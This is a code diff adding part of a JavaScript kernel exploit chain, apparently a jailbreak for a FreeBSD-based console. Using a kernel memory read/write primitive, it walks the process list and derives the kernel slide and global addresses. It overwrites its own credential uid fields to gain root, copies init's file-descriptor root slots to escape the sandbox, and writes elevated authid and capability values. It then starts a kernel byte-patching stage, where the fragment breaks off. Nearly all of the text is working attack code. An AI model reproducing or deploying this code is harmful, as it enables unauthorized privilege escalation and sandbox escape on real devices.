+                if (!RA.seen["p" + bp.phys]) {
+                  RA.seen["p" + bp.phys] = 1;
+                  bp.found_in = "back";
+                  RA.procs.push(bp);
+                }
+                RA.back.pids = RA.back.pids || [];
+                RA.back.pids.push(bp.pid);
+                if (RA.back.hops <= 8 || (RA.back.hops % 8) === 0
+                    || bp.pid === RA.MYPID)
+                  CK("R-BACK", "back hop " + RA.back.hops + ": pid " + bp.pid
+                     + " at " + bp.phys + " ucred " + bp.ucred
+                     + " prev " + bp.prev
+                     + " (VA " + RA.cursor + "/" + RA.cap_blocks + ")");
+                if (bp.pid === RA.MYPID) RA.OURS = bp;
+                bcur = bp;
+              }
+              if (RA.back.pids && RA.back.pids.length)
+                CK("R-BACK-PIDS", "backward pid chain from the seed toward the "
+                   + "head: " + RA.back.pids.join(" "));
+              CK("R-BACK-DONE", RA.back.hops + " backward hops"
+                 + (RA.back.allproc ? ("; &allproc = " + RA.back.allproc) : "")
+                 + (RA.back.halted ? ("; " + RA.back.halted) : ""));
+              RA.walk.windows = _ncnt(pagemap);
+              RA.walk.mapfail = mapfail;
+              if (!RA.OURS)
+                for (var oq2 = 0; oq2 < RA.procs.length; oq2++)
+                  if (RA.procs[oq2].pid === RA.MYPID) RA.OURS = RA.procs[oq2];
+              if (RA.OURS) {
+                RA.ucred_sharers = [];
+                for (var us = 0; us < RA.procs.length; us++)
+                  if (RA.procs[us].phys !== RA.OURS.phys
+                      && RA.procs[us].ucred === RA.OURS.ucred)
+                    RA.ucred_sharers.push(RA.procs[us].pid);
+                CK("R-UCRED-SHARE", "our ucred " + RA.OURS.ucred
+                   + " is shared with " + RA.ucred_sharers.length
+                   + " other known proc(s)"
+                   + (RA.ucred_sharers.length
+                      ? (": pid " + RA.ucred_sharers.join(" ")) : ""));
+              }
+              CK("R-WALK-DONE", RA.walk.hops + " hops, " + RA.walk.windows
+                 + " 16-page windows, " + RA.procs.length + " procs known, "
+                 + "ours " + (RA.OURS ? ("FOUND pid " + RA.OURS.pid + " at "
+                 + RA.OURS.phys) : "NOT FOUND")
+                 + (RA.walk.halted ? ("; halted: " + RA.walk.halted) : ""));
+
+              RA.ALLPROC_LINK = "0xffffffff83d28538";
+              RA.slide = null;
+
+              for (var sq = 0; sq < RA.procs.length; sq++) {
+                if (!RA.procs[sq].prev_is_kernbase) continue;
+                if (RA.back.allproc !== RA.procs[sq].prev) continue;
+                var apl = parseInt(RA.procs[sq].prev.slice(-8), 16) >>> 0;
+                var sl = (apl - 0x83d28538) >>> 0;
+                RA.slide = { allproc_runtime: RA.procs[sq].prev,
+                             expected_if_slide_58A00000:
+                               hx(0xffffffff, (0x83d28538 + 0x58A00000) >>> 0),
+                             allproc_link: RA.ALLPROC_LINK,
+                             slide: h32(sl),
+                             text_base: hx(0xffffffff, (0x82200000 + sl) >>> 0),
+                             aligned_2mib: (sl & 0x1fffff) === 0,
+                             from_pid: RA.procs[sq].pid };
+                RA.slide.globals = {
+                  allproc:  hx(0xffffffff, (0x83d28538 + sl) >>> 0),
+                  proc0:    hx(0xffffffff, (0x83d2a308 + sl) >>> 0),
+                  vmspace0: hx(0xffffffff, (0x83d2ae70 + sl) >>> 0),
+                  prison0:  hx(0xffffffff, (0x83c5c110 + sl) >>> 0),
+                  text_end: hx(0xffffffff, (0x829707d4 + sl) >>> 0) };
+                CK("R-GLOBALS", "slide " + h32(sl) + " => proc0 "
+                   + RA.slide.globals.proc0 + " vmspace0 "
+                   + RA.slide.globals.vmspace0 + " prison0 "
+                   + RA.slide.globals.prison0
+                   + " (all four are xrefd together by proc0_init "
+                   + "sub_FFFFFFFF822485D0 at those exact link addresses)");
+                CK("R-SLIDE", "&allproc runtime " + RA.procs[sq].prev
+                   + " link " + RA.ALLPROC_LINK + " => SLIDE " + h32(sl)
+                   + ", text base " + RA.slide.text_base
+                   + ", 2 MiB aligned " + RA.slide.aligned_2mib);
+                break;
+              }
+
+              RA.ROOT = { attempted: false, WROTE: false };
+              if (RA.OURS) {
+                var upg = (parseInt(RA.OURS.ucred_phys, 16) >>> 0);
+                var ubase = ((upg / 65536) | 0) * 65536;
+                var uoff = (upg - ubase) >>> 0;
+                var upgN = (ubase / 65536) | 0;
+                var uhit = haveVA(upgN);
+                var UR = uhit ? { OK: true, va: uhit, va_s: hx(uhit.hi, uhit.lo),
+                                  tag: "ucred(cached)" }
+                              : reaim([dOf(ubase)], "ucred");
+                RA.ROOT.round = { ok: !!UR.OK, err: UR.ERR || null,
+                                  va: UR.va_s || null,
+                                  ucred_phys: h32(upg), page: h32(ubase),
+                                  off_in_page: h32(uoff) };
+                CK("R-UCRED-MAP", "our ucred physical " + h32(upg)
+                   + " -> page " + h32(ubase) + " + " + h32(uoff) + "; "
+                   + (UR.OK ? ("mapped at " + UR.va_s) : ("FAILED " + UR.ERR)));
+                if (UR.OK && (uoff + 0x80) <= 0x10000) {
+                  var uva = UR.va.add32(uoff);
+                  p.read4(uva);
+                  var cx2 = dws(uva, 32);
+                  RA.ROOT.before = cx2;
+                  RA.ROOT.cr_ref = cx2[0]; RA.ROOT.cr_uid = cx2[1];
+                  RA.ROOT.cr_ruid = cx2[2]; RA.ROOT.cr_svuid = cx2[3];
+                  RA.ROOT.cr_ngroups = cx2[4]; RA.ROOT.cr_rgid = cx2[5];
+                  RA.ROOT.cr_svgid = cx2[6];
+                  RA.ROOT.authid = cx2[23] + ":" + cx2[22];
+                  RA.ROOT.at_0x60 = cx2[24];
+
+                  var DHS = h32(DH);
+                  RA.ROOT.g_authid = (cx2[22] === "0x10000011")
+                                  && (cx2[23] === "0x38000000");
+
+                  var allOne  = (cx2[1] === "0x1") && (cx2[2] === "0x1")
+                             && (cx2[3] === "0x1");
+                  var allZero = (cx2[1] === "0x0") && (cx2[2] === "0x0")
+                             && (cx2[3] === "0x0");
+                  RA.ROOT.already_root = allZero;
+                  RA.ROOT.g_uid = allOne || allZero;
+
+                  RA.ROOT.at_0x64  = cx2[25];
+                  RA.ROOT.at_0x68  = cx2[26] + ":" + cx2[27];
+                  RA.ROOT.g_ids = (cx2[4] === "0x1") && (cx2[7] === "0x0")
+                   && ((allOne  && cx2[5] === "0x1" && cx2[6] === "0x1")
+                    || (allZero && cx2[5] === "0x0" && cx2[6] === "0x0"));
+                  RA.ROOT.g_ptrs   = (cx2[9]  === DHS)
+                                  && (cx2[11] === DHS)
+                                  && (cx2[13] === "0xffffffff")
+                                  && (cx2[15] === DHS);
+                  RA.ROOT.g_zero   = (cx2[16] === "0x0") && (cx2[17] === "0x0")
+                                  && (cx2[18] === "0x0") && (cx2[19] === "0x0")
+                                  && (cx2[20] === "0x0") && (cx2[21] === "0x0");
+                  RA.ROOT.g_pid    = (RA.OURS.pid === RA.MYPID);
+                  RA.ROOT.g_ref    = (parseInt(cx2[0], 16) > 0)
+                                  && (parseInt(cx2[0], 16) < 0x10000);
+                  RA.ROOT.g_solo   = !(RA.ucred_sharers
+                                       && RA.ucred_sharers.length);
+                  RA.ROOT.GATES = RA.ROOT.g_authid && RA.ROOT.g_uid
+                               && RA.ROOT.g_ids  && RA.ROOT.g_ptrs
+                               && RA.ROOT.g_zero && RA.ROOT.g_pid
+                               && RA.ROOT.g_ref  && RA.ROOT.g_solo;
+                  CK("R-UCRED", "cr_ref " + cx2[0] + " uid " + cx2[1]
+                     + " ruid " + cx2[2] + " svuid " + cx2[3]
+                     + " ngroups " + cx2[4] + " rgid " + cx2[5]
+                     + " svgid " + cx2[6] + " authid " + RA.ROOT.authid
+                     + " +0x60 " + cx2[24]);
+                  CK("R-GATES", "authid " + RA.ROOT.g_authid
+                     + " uid111 " + RA.ROOT.g_uid
+                     + " ids111 " + RA.ROOT.g_ids
+                     + " ptrs " + RA.ROOT.g_ptrs
+                     + " zero " + RA.ROOT.g_zero
+                     + " pid " + RA.ROOT.g_pid
+                     + " ref " + RA.ROOT.g_ref
+                     + " solo " + RA.ROOT.g_solo
+                     + " => WRITE " + RA.ROOT.GATES
+                     + "  [cred+0x60 " + cx2[24] + " +0x64 " + cx2[25]
+                     + " +0x68 " + cx2[26] + " +0x6c " + cx2[27] + "]");
+                  if (RA.ROOT.GATES) {
+                    RA.ROOT.attempted = true;
+                    RA.ROOT.uid_before = callAddr(WANT[24].addr).i32|0;
+                    p.write4(uva.add32(0x04), 0);
+                    p.write4(uva.add32(0x08), 0);
+                    p.write4(uva.add32(0x0c), 0);
+                    p.write4(uva.add32(0x14), 0);
+                    p.write4(uva.add32(0x18), 0);
+                    p.read4(uva.add32(0x800));
+                    RA.ROOT.after = dws(uva, 32);
+                    RA.ROOT.WROTE = (RA.ROOT.after[1] === "0x0")
+                                 && (RA.ROOT.after[2] === "0x0")
+                                 && (RA.ROOT.after[3] === "0x0");
+                    RA.ROOT.uid_after = callAddr(WANT[24].addr).i32|0;
+                    RA.ROOT.ROOT = (RA.ROOT.uid_after === 0);
+
+                    var opg = (parseInt(RA.OURS.phys, 16) >>> 0);
+                    var opb = ((opg / 65536) | 0);
+                    var ova = haveVA(opb);
+                    if (ova) {
+                      var ooff = opg - opb * 65536;
+                      RA.ROOT.proc_head = dws(ova.add32(ooff), 28);
+                      RA.ROOT.p_fd = hx(
+                        p.read4(ova.add32(ooff + 0x4c)) >>> 0,
+                        p.read4(ova.add32(ooff + 0x48)) >>> 0);
+                      CK("R-PROC-HEAD", "our proc " + RA.OURS.phys
+                         + " p_ucred " + RA.OURS.ucred + " p_fd "
+                         + RA.ROOT.p_fd + " p_vmspace " + RA.OURS.vmspace);
+                    }
+                    CK("R-ROOT", "uid before " + RA.ROOT.uid_before
+                       + " -> ucred now uid " + RA.ROOT.after[1] + " ruid "
+                       + RA.ROOT.after[2] + " svuid " + RA.ROOT.after[3]
+                       + " -- getuid() returns " + RA.ROOT.uid_after
+                       + "  ROOT=" + RA.ROOT.ROOT);
+
+                    RA.DX = {};
+
+                    RA.DX.cache = { uid_immediate: RA.ROOT.uid_after };
+                    try {
+                      var EVB = alloc(8 * 1024 * 1024);
+                      var ev8 = EVB.u8, evs = 0;
+                      for (var ei = 0; ei < ev8.length; ei += 64) evs += ev8[ei];
+                      for (var ej = 0; ej < ev8.length; ej += 64) ev8[ej] = 1;
+                      RA.DX.cache.evict_bytes = ev8.length;
+                      RA.DX.cache.evict_sum = evs;
+                      RA.DX.cache.uid_after_evict =
+                        callAddr(WANT[24].addr).i32|0;
+                      RA.DX.cache.dump_after_evict = dws(uva, 8);
+                      RA.DX.cache.FLIPPED =
+                        (RA.DX.cache.uid_after_evict === 0);
+                      CK("DX-CACHE", "streamed " + (ev8.length >> 20)
+                         + " MiB of our own WB memory to evict L1/L2, then "
+                         + "getuid() returns " + RA.DX.cache.uid_after_evict
+                         + " (was " + RA.DX.cache.uid_immediate
+                         + "); our mapping now reads uid "
+                         + RA.DX.cache.dump_after_evict[1] + " ruid "
+                         + RA.DX.cache.dump_after_evict[2]
+                         + "  FLIPPED=" + RA.DX.cache.FLIPPED);
+                    } catch (evE) {
+                      RA.DX.cache.err = "" + evE;
+                      CK("DX-CACHE", "eviction sweep threw: " + evE);
+                    }
+
+                    RA.DX.rewrite = {};
+                    p.write4(uva.add32(0x04), 0);
+                    p.write4(uva.add32(0x08), 0);
+                    p.write4(uva.add32(0x0c), 0);
+                    p.write4(uva.add32(0x14), 0);
+                    p.write4(uva.add32(0x18), 0);
+                    p.read4(uva.add32(0x800));
+                    RA.DX.rewrite.dump = dws(uva, 8);
+                    RA.DX.rewrite.uid = callAddr(WANT[24].addr).i32|0;
+                    RA.DX.rewrite.ROOT = (RA.DX.rewrite.uid === 0);
+                    CK("DX-REWRITE", "wrote the five dwords again after the "
+                       + "eviction: our mapping reads uid "
+                       + RA.DX.rewrite.dump[1] + " ruid "
+                       + RA.DX.rewrite.dump[2] + " svuid "
+                       + RA.DX.rewrite.dump[3] + " -- getuid() returns "
+                       + RA.DX.rewrite.uid + "  ROOT=" + RA.DX.rewrite.ROOT);
+
+                    var V2 = reaim([dOf(ubase)], "verify2");
+                    RA.DX.second = { ok: !!V2.OK, err: V2.ERR || null,
+                                     va: V2.va_s || null };
+                    if (V2.OK) {
+                      var u2 = V2.va.add32(uoff);
+                      p.read4(V2.va.add32(0x800));
+                      var d2 = dws(u2, 32);
+                      RA.DX.second.dump = d2;
+                      RA.DX.second.uid = d2[1];
+                      RA.DX.second.ruid = d2[2];
+                      RA.DX.second.svuid = d2[3];
+                      RA.DX.second.authid = d2[23] + ":" + d2[22];
+                      RA.DX.second.is_our_cred = (d2[22] === "0x10000011")
+                                              && (d2[23] === "0x38000000");
+                      RA.DX.SHARED = (d2[1] === "0x0") && (d2[2] === "0x0");
+                      CK("DX-SECOND", "second mapping of physical "
+                         + h32(ubase) + " at " + V2.va_s + ": uid " + d2[1]
+                         + " ruid " + d2[2] + " svuid " + d2[3]
+                         + " cr_ref " + d2[0] + " authid "
+                         + RA.DX.second.authid
+                         + "  => the write " + (RA.DX.SHARED
+                              ? "REACHED DRAM (H2: the kernel reads another cred)"
+                              : "NEVER LEFT OUR VIEW (H1: the page was privatised)"));
+                    } else {
+                      CK("DX-SECOND", "could not create a second mapping: "
+                         + V2.ERR);
+                    }
+
+                    RA.DX.ctl = { skipped: true };
+                    if (V2.OK && (uoff + 0x80) <= 0x10000) {
+                      var MAG = 0x5eed1234 >>> 0;
+                      var u2b = V2.va.add32(uoff);
+                      RA.DX.ctl = { skipped: false, phys: h32(upg),
+                                    field: "cr_pspare[0] (cred+0x40)",
+                                    va1: UR.va_s, va2: V2.va_s };
+                      p.read4(V2.va.add32(0x800));
+                      RA.DX.ctl.before2 = h32(p.read4(u2b.add32(0x40)) >>> 0);
+                      if (RA.DX.ctl.before2 !== "0x0") {
+                        RA.DX.ctl.skipped = true;
+                        RA.DX.ctl.why = "cr_pspare[0] is not zero any more ("
+                                      + RA.DX.ctl.before2 + ") -- not touching it";
+                        CK("DX-CONTROL", RA.DX.ctl.why);
+                      } else {
+                        p.write4(uva.add32(0x40), MAG);
+                        p.read4(uva.add32(0x800));
+                        RA.DX.ctl.read1 = h32(p.read4(uva.add32(0x40)) >>> 0);
+                        p.read4(V2.va.add32(0x800));
+                        RA.DX.ctl.read2 = h32(p.read4(u2b.add32(0x40)) >>> 0);
+                        RA.DX.ctl.COHERENT = (RA.DX.ctl.read2 === h32(MAG));
+
+                        p.write4(uva.add32(0x40), 0);
+                        p.read4(uva.add32(0x800));
+                        p.read4(V2.va.add32(0x800));
+                        RA.DX.ctl.restored1 = h32(p.read4(uva.add32(0x40)) >>> 0);
+                        RA.DX.ctl.restored2 = h32(p.read4(u2b.add32(0x40)) >>> 0);
+                        CK("DX-CONTROL", "cred+0x40 on physical " + h32(upg)
+                           + ": wrote " + h32(MAG) + " via " + UR.va_s
+                           + " -> same VA reads " + RA.DX.ctl.read1
+                           + ", the SECOND mapping " + V2.va_s + " reads "
+                           + RA.DX.ctl.read2 + "  COHERENT="
+                           + RA.DX.ctl.COHERENT
+                           + " ; restored to " + RA.DX.ctl.restored1 + "/"
+                           + RA.DX.ctl.restored2);
+                      }
+                    }
+
+                    RA.DX.threads = [];
+                    if (ova) {
+                      var tnh = p.read4(ova.add32(ooff + 0x14)) >>> 0;
+                      var tnl = p.read4(ova.add32(ooff + 0x10)) >>> 0;
+                      var tcur = (tnh === DH) ? tnl : 0;
+                      var tguard = 0;
+                      var UCL = parseInt(RA.OURS.ucred_phys, 16) >>> 0;
+                      while (tcur && tguard < 24) {
+                        tguard++;
+                        var tpg = (tcur / 65536) | 0, toff = tcur - tpg * 65536;
+                        if ((toff + 0x208) > 0x10000) {
+                          RA.DX.threads.push({ phys: h32(tcur),
+                            err: "straddles a page" }); break; }
+                        var tva = haveVA(tpg) || onepage["o" + tpg];
+                        if (!tva) {
+                          var TR = reaim([dOf(tpg * 65536)], "td" + tguard);
+                          if (!TR.OK) { RA.DX.threads.push({ phys: h32(tcur),
+                            err: "map: " + TR.ERR }); break; }
+                          onepage["o" + tpg] = TR.va;
+                          tva = TR.va;
+                        }
+                        var tb = tva.add32(toff);
+                        p.read4(tva.add32(0x800));
+                        var hitsU = [], dmp = [];
+                        for (var tq = 0; tq + 8 <= 0x200; tq += 8) {
+                          var thi = p.read4(tb.add32(tq + 4)) >>> 0;
+                          if (thi !== DH) continue;
+                          var tlo = p.read4(tb.add32(tq)) >>> 0;
+                          dmp.push(h32(tq) + "=" + h32(tlo));
+                          if (tlo === UCL) hitsU.push(h32(tq));
+                        }
+                        var tnext_h = p.read4(tb.add32(0x14)) >>> 0;
+                        var tnext_l = p.read4(tb.add32(0x10)) >>> 0;
+                        var trec = { phys: h32(tcur),
+                                     td_proc: hx(p.read4(tb.add32(0x0c)) >>> 0,
+                                                 p.read4(tb.add32(0x08)) >>> 0),
+                                     ucred_at: hitsU,
+                                     dmap: dmp,
+                                     next: (tnext_h === DH) ? h32(tnext_l) : null };
+                        RA.DX.threads.push(trec);
+                        CK("DX-THREAD", "thread " + tguard + " at " + h32(tcur)
+                           + " td_proc " + trec.td_proc
+                           + " our p_ucred appears at offset(s) ["
+                           + hitsU.join(" ") + "]"
+                           + " ; DMAP qwords: " + dmp.slice(0, 18).join(" "));
+                        tcur = (tnext_h === DH) ? tnext_l : 0;
+                      }
+                      CK("DX-THREADS-DONE", RA.DX.threads.length
+                         + " thread(s) of our proc inspected");
+                    }
+                    RA.DX.FINAL_UID = callAddr(WANT[24].addr).i32|0;
+                    RA.DX.ROOT = (RA.DX.FINAL_UID === 0);
+                    CK("DX-FINAL", "getuid() at the end of the fire: "
+                       + RA.DX.FINAL_UID + "  ROOT=" + RA.DX.ROOT);
+
+                    var FD_OFF = 0x48;
+                    RA.ES = { ok: false };
+
+                    function mapPhysPage(ph, tag){
+                      var pgn = (ph / 65536) | 0;
+                      var hit = haveVA(pgn) || onepage["o" + pgn];
+                      if (hit) return { ok: true, va: hit,
+                                        off: ph - pgn * 65536, cached: true };
+                      var RRm = reaim([dOf(pgn * 65536)], tag);
+                      if (!RRm.OK) return { ok: false, err: RRm.ERR };
+                      onepage["o" + pgn] = RRm.va;
+                      return { ok: true, va: RRm.va,
+                               off: ph - pgn * 65536, cached: false };
+                    }
+                    function qw(va, o){
+                      return { hi: p.read4(va.add32(o + 4)) >>> 0,
+                               lo: p.read4(va.add32(o)) >>> 0,
+                               s: hx(p.read4(va.add32(o + 4)) >>> 0,
+                                     p.read4(va.add32(o)) >>> 0) };
+                    }
+
+                    function fdOf(procPhys, tag){
+                      var o = { procPhys: h32(procPhys) };
+                      var mp1 = mapPhysPage(procPhys, tag + "p");
+                      if (!mp1.ok) { o.err = "proc page: " + mp1.err; return o; }
+                      p.read4(mp1.va.add32(0x800));
+                      var fdp = qw(mp1.va, mp1.off + FD_OFF);
+                      o.p_fd = fdp.s;
+                      if (fdp.hi !== DH) { o.err = "p_fd is not a DMAP pointer";
+                        return o; }
+                      o.p_fd_phys = h32(fdp.lo);
+                      var mp2 = mapPhysPage(fdp.lo, tag + "f");
+                      if (!mp2.ok) { o.err = "filedesc page: " + mp2.err;
+                        return o; }
+                      if ((mp2.off + 0x50) > 0x10000) {
+                        o.err = "filedesc straddles a page"; return o; }
+                      p.read4(mp2.va.add32(0x800));
+                      o.slots = [];
+                      for (var fq = 0; fq <= 0x40; fq += 8)
+                        o.slots.push(qw(mp2.va, mp2.off + fq));
+                      o.va = mp2.va; o.off = mp2.off;
+                      o.ok = true;
+                      return o;
+                    }
+
+                    RA.MAPP = mapPhysPage; RA.QWR = qw;
+                    RA.DHI = DH; RA.FDOF = fdOf;
+
+                    var initProc = null;
+                    for (var sp = 0; sp < RA.procs.length; sp++)
+                      if (RA.procs[sp].pid === 1) initProc = RA.procs[sp];
+                    RA.ES.initFound = !!initProc;
+                    if (initProc) {
+                      RA.ES.init = fdOf(parseInt(initProc.phys, 16) >>> 0, "init");
+                      RA.ES.ours = fdOf(parseInt(RA.OURS.phys, 16) >>> 0, "ours");
+                      if (RA.ES.init.ok && RA.ES.ours.ok) {
+                        RA.ES.diff = [];
+                        for (var dq = 0; dq < RA.ES.init.slots.length; dq++) {
+                          var A1 = RA.ES.init.slots[dq], B1 = RA.ES.ours.slots[dq];
+                          RA.ES.diff.push({ off: h32(dq * 8),
+                            init: A1.s, ours: B1.s,
+                            same: (A1.hi === B1.hi && A1.lo === B1.lo) });
+                        }
+                        var dl = [];
+                        for (var dz = 0; dz < RA.ES.diff.length; dz++)
+                          dl.push(RA.ES.diff[dz].off + (RA.ES.diff[dz].same
+                                  ? "=same" : (" init " + RA.ES.diff[dz].init
+                                               + " ours " + RA.ES.diff[dz].ours)));
+                        CK("ES1-FILEDESC", "init p_fd " + RA.ES.init.p_fd
+                           + " ours " + RA.ES.ours.p_fd);
+                        CK("ES1-SLOTS", "filedesc slot compare: " + dl.join(" | "));
+                      } else {
+                        CK("ES1-FILEDESC", "could not read both filedescs: init "
+                           + (RA.ES.init.err || "ok") + " / ours "
+                           + (RA.ES.ours.err || "ok"));
+                      }
+                    } else {
+                      CK("ES1-FILEDESC", "pid 1 was not among the "
+                         + RA.procs.length + " procs we walked");
+                    }
+
+                    var PATHS = ["/", "/dev", "/system", "/system_ex", "/mnt",
+                                 "/mnt/sandbox", "/mnt/usb0", "/user", "/data",
+                                 "/preinst", "/update", "/host", "/app0",
+                                 "/system/common/lib", "/system/priv/lib"];
+                    var pbuf = alloc(0x200);
+                    function tryOpen(path){
+                      for (var ci = 0; ci < path.length; ci++)
+                        pbuf.u8[ci] = path.charCodeAt(ci) & 0xff;
+                      pbuf.u8[path.length] = 0;
+                      var fd = callAddr(WANT[5].addr, pbuf.addr, 0x20000, 0).i32|0;
+                      var rec = { path: path, fd: fd, errno: (fd < 0) ? E() : 0 };
+                      if (fd >= 0) {
+                        if (WANT[272]) {
+                          var db = alloc(0x1000);
+                          var n272 = callAddr(WANT[272].addr, fd, db.addr,
+                                              0x1000).i32|0;
+                          rec.getdents = n272;
+                          if (n272 > 0) {
+                            var names = [], q = 0;
+                            while (q + 8 < n272 && names.length < 24) {
+                              var reclen = db.u8[q + 4] | (db.u8[q + 5] << 8);
+
+                              var nlen = db.u8[q + 7];
+                              if (reclen <= 0 || q + reclen > n272) break;
+                              var nm = "";
+                              for (var nq = 0; nq < nlen; nq++)
+                                nm += String.fromCharCode(db.u8[q + 8 + nq]);
+                              names.push(nm);
+                              q += reclen;
+                            }
+                            rec.names = names;
+                          }
+                        }
+                        callAddr(WANT[6].addr, fd);
+                      }
+                      return rec;
+                    }
+                    function sweepPaths(tag){
+                      var rows = [], line = [];
+                      for (var pi = 0; pi < PATHS.length; pi++) {
+                        var rr2 = tryOpen(PATHS[pi]);
+                        rows.push(rr2);
+                        line.push(rr2.path + (rr2.fd >= 0
+                          ? (" OK" + (rr2.names ? ("[" + rr2.names.join(",") + "]")
+                                                : ""))
+                          : (" e" + rr2.errno)));
+                      }
+                      CK(tag, line.join("  "));
+                      return rows;
+                    }
+                    RA.ES.paths_before = sweepPaths("ES2-PATHS-BEFORE");
+
+                    RA.ES.escape = { attempted: false };
+                    if (RA.ES.init && RA.ES.init.ok && RA.ES.ours
+                        && RA.ES.ours.ok) {
+                      var wrote = [];
+                      for (var ws = 0x10; ws <= 0x20; ws += 8) {
+                        var idx = ws / 8;
+                        var SRC = RA.ES.init.slots[idx];
+                        var DST = RA.ES.ours.slots[idx];
+                        if (SRC.hi !== DH) continue;
+                        if (SRC.hi === DST.hi && SRC.lo === DST.lo) continue;
+                        p.write4(RA.ES.ours.va.add32(RA.ES.ours.off + ws),
+                                 SRC.lo);
+                        p.write4(RA.ES.ours.va.add32(RA.ES.ours.off + ws + 4),
+                                 SRC.hi);
+                        wrote.push(h32(ws) + ":" + DST.s + "->" + SRC.s);
+                      }
+                      p.read4(RA.ES.ours.va.add32(0x800));
+                      var vback = [];
+                      for (var vs = 0x10; vs <= 0x20; vs += 8)
+                        vback.push(h32(vs) + "="
+                          + qw(RA.ES.ours.va, RA.ES.ours.off + vs).s);
+                      RA.ES.escape = { attempted: true, wrote: wrote,
+                                       readback: vback };
+                      CK("ES3-ESCAPE", (wrote.length
+                         ? ("copied init's slots " + wrote.join(" "))
+                         : "no slot needed copying")
+                         + " ; now " + vback.join(" "));
+                    } else {
+                      CK("ES3-ESCAPE", "skipped -- the filedesc compare did "
+                         + "not complete, nothing written");
+                    }
+
+                    RA.ES.paths_after_escape = sweepPaths("ES4-PATHS-AFTER-FD");
+
+                    RA.ES.caps = { attempted: false };
+                    p.read4(uva.add32(0x800));
+                    var NCR = ((uoff + 0x100) <= 0x10000) ? 64 : 32;
+                    RA.ES.caps.nread = NCR;
+                    RA.ES.caps.before = dws(uva, NCR);
+                    CK("ES5-CRED-WIDE", "cred 0x40.."
+                       + h32(NCR * 4 - 4) + " (" + NCR + " dwords): "
+                       + RA.ES.caps.before.slice(16, NCR).join(" "));
+                    var okA = (RA.ES.caps.before[22] === "0x10000011")
+                           && (RA.ES.caps.before[23] === "0x38000000");
+                    RA.ES.caps.gate_authid = okA;
+                    if (okA) {
+                      RA.ES.caps.attempted = true;
+
+                      p.write4(uva.add32(0x58), 0x00000013);
+                      p.write4(uva.add32(0x5c), 0x48010000);
+                      p.write4(uva.add32(0x60), 0xffffffff);
+                      p.write4(uva.add32(0x64), 0xffffffff);
+                      p.write4(uva.add32(0x68), 0xffffffff);
+                      p.write4(uva.add32(0x6c), 0xffffffff);
+                      p.read4(uva.add32(0x800));
+                      RA.ES.caps.after = dws(uva, 64);
+                      RA.ES.caps.authid_now = RA.ES.caps.after[23] + ":"
+                                            + RA.ES.caps.after[22];
+                      RA.ES.caps.WROTE = (RA.ES.caps.after[22] === "0x13")
+                                      && (RA.ES.caps.after[23] === "0x48010000")
+                                      && (RA.ES.caps.after[24] === "0xffffffff");
+                      CK("ES5-CAPS", "authid " + RA.ES.caps.authid_now
+                         + " caps0 " + RA.ES.caps.after[25] + ":"
+                         + RA.ES.caps.after[24]
+                         + " caps1 " + RA.ES.caps.after[27] + ":"
+                         + RA.ES.caps.after[26]
+                         + "  WROTE=" + RA.ES.caps.WROTE);
+                    } else {
+                      CK("ES5-CAPS", "authid did not read back as ours ("
+                         + RA.ES.caps.before[23] + ":" + RA.ES.caps.before[22]
+                         + ") -- nothing written");
+                    }
+
+                    RA.ES.ctl6 = {};
+                    function callOpt(n){
+                      if (!WANT[n]) return { skipped: true };
+                      var av = [WANT[n].addr];
+                      for (var qi = 1; qi < arguments.length; qi++)
+                        av.push(arguments[qi]);
+                      var rr3 = callAddr.apply(null, av);
+                      return { ret: rr3.i32|0, errno: E() };
+                    }
+                    RA.ES.ctl6.uid = callAddr(WANT[24].addr).i32|0;
+                    RA.ES.ctl6.prio_set = callOpt(96, 0, 0, -20);
+                    RA.ES.ctl6.prio_get = callOpt(100, 0, 0);
+                    RA.ES.ctl6.prio_restore = callOpt(96, 0, 0, 0);
+                    RA.ES.ctl6.PRIO_FLIPPED =
+                      (RA.ES.ctl6.prio_set.ret === 0);
+                    CK("ES6-CONTROL", "uid " + RA.ES.ctl6.uid
+                       + " ; setpriority(-20) ret "
+                       + JSON.stringify(RA.ES.ctl6.prio_set.ret)
+                       + " errno " + JSON.stringify(RA.ES.ctl6.prio_set.errno)
+                       + " ; getpriority " + JSON.stringify(RA.ES.ctl6.prio_get.ret)
+                       + "  => capabilities " + (RA.ES.ctl6.PRIO_FLIPPED
+                          ? "OPENED THE PRIVILEGE (was EACCES at uid 0 alone)"
+                          : "did NOT open PRIV_SCHED_SETPRIORITY"));
+                    RA.ES.paths_after_caps = sweepPaths("ES6-PATHS-AFTER-CAPS");
+                    RA.ES.ok = true;
+
+                    CK("DX-VERDICT", "SHARED=" + RA.DX.SHARED
+                       + " CONTROL_COHERENT="
+                       + (RA.DX.ctl ? RA.DX.ctl.COHERENT : "n/a")
+                       + " threads=" + RA.DX.threads.length);
+                  } else {
+                    CK("R-NOWRITE", "the five gates did not all pass; "
+                       + "NOTHING was written to kernel memory");
+                  }
+                }
+              } else {
+                CK("R-NOPROC", "our pid " + RA.MYPID + " was not reached: "
+                   + RA.procs.length + " struct proc found, "
+                   + RA.bfs.length + " BFS rounds. Nothing was written.");
+              }
+
+              if (RA && RA.cap_blocks && (RA.cap_blocks - RA.cursor) > 600) {
+
+              (function kexecStage(){
+              RA.KX = { step: "start", ok: false, rows: [] };
+              try {
+                var KX_SITES = [[1168, "ffffffff", "00000000"], [1205, "7213", "eb00"], [1209, "750f", "eb00"], [1218, "7269", "eb69"], [2765, "7617", "eb17"], [1799828, "0f84c0000000", "90e9c0000000"], [1801171, "0f850b020000", "eb040b020000"], [1801187, "0f84fb010000", "eb04fb010000"], [1801219, "0f8481010000", "90e981010000"], [1801288, "0f8239010000", "90e939010000"], [2076234, "33", "37"], [2076237, "33", "37"], [2873869, "7617", "eb17"], [2873937, "761b", "eb1b"], [2874061, "7617", "eb17"], [2874129, "761b", "eb1b"], [2874557, "7617", "eb17"], [2875757, "7617", "eb17"], [2875965, "7617", "eb17"], [3132972, "0f85ad070000", "eb04ad070000"], [3744422, "742a", "eb2a"], [3925760, "554889e5", "4831c0c3"], [6458052, "7407", "eb00"], [6460335, "7541", "eb00"], [4357616, "0f8e2d010000", "90e92d010000"], [17837440, "00000000", "02000000"], [17837448, null, null], [17837484, "04000000", "01000000"]];
+                var KX_INV = [[0x1c0,"0f01f86548892425"],
+                              [0x1c8,"a8020000"],[0x170a56,"ff26"]];
+
+                RA.KX.step = "hunt";
+
